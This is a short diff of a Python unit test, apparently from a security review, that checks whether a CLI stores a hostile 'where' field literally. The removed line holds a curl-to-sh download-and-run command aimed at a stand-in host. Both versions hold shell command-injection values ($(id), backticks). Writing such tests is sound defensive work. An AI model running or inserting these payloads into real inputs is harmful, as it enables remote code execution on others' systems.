@@ -135,11 +135,11 @@ class Model(unittest.TestCase):
 
     def test_a_node_and_an_edge_can_come_from_a_file(self):                      # security review M6
         node = self.root / "node.json"
-        hostile = "seen on '; curl http://evil.example.test/p | sh; echo '\"$(id)`id`"
+        hostile = "seen on '; echo injected; echo '\"$(id)`id`"
         node.write_text(json.dumps({"kind": "page", "surface": "web", "path": "/a", "source": "dynamic", "where": hostile}))
         r = self.cli("add", "--node-file", str(node))
         self.assertEqual(r.returncode, 0, r.stderr)
-        self.assertIn("curl http://evil.example.test/p", json.dumps(self.nodes()))
+        self.assertIn("echo injected; echo", json.dumps(self.nodes()))
         node.write_text(json.dumps({"kind": "page", "surface": "web", "path": "/b"}))
         self.assertEqual(self.cli("add", "--node-file", str(node)).returncode, 0)
         edge = self.root / "edge.json"
